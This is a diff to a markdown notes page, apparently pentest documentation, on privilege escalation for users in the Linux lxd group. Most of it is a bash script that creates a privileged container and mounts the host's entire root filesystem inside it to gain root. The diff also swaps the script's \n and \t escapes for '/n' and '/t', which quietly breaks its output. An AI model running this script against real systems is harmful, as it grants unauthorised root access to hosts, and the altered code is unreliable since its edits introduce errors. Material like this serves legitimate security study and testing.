@@ -1,4 +1,4 @@
----
+﻿---
 description: >-
   User Group (lxd) notes for Linux privilege escalation, with enumeration steps, exploitation examples, and reporting-focused validation.
 icon: users
@@ -41,15 +41,15 @@ This script exploits the LXC vulnerability to execute commands with elevated pri
 <pre class="language-bash"><code class="lang-bash">#!/usr/bin/env bash
 
 <strong>function helpPanel(){
-</strong>  echo -e "\nUsage:"
-  echo -e "\t[-f] Filename (.tar.gz alpine file)"
-  echo -e "\t[-h] Show this help panel\n"
+</strong>  echo -e "/nUsage:"
+  echo -e "/t[-f] Filename (.tar.gz alpine file)"
+  echo -e "/t[-h] Show this help panel/n"
   exit 1
 }
 
 function createContainer(){
   lxc image import $filename --alias alpine &#x26;&#x26; lxd init --auto
-  echo -e "[*] Listing images...\n" &#x26;&#x26; lxc image list
+  echo -e "[*] Listing images.../n" &#x26;&#x26; lxc image list
   lxc init alpine privesc -c security.privileged=true
   lxc config device add privesc giveMeRoot disk source=/ path=/mnt/root recursive=true
   lxc start privesc
@@ -58,7 +58,7 @@ function createContainer(){
 }
 
 function cleanup(){
-  echo -en "\n[*] Removing container..."
+  echo -en "/n[*] Removing container..."
   lxc stop privesc &#x26;&#x26; lxc delete privesc &#x26;&#x26; lxc image delete alpine
   echo " [√]"
 }
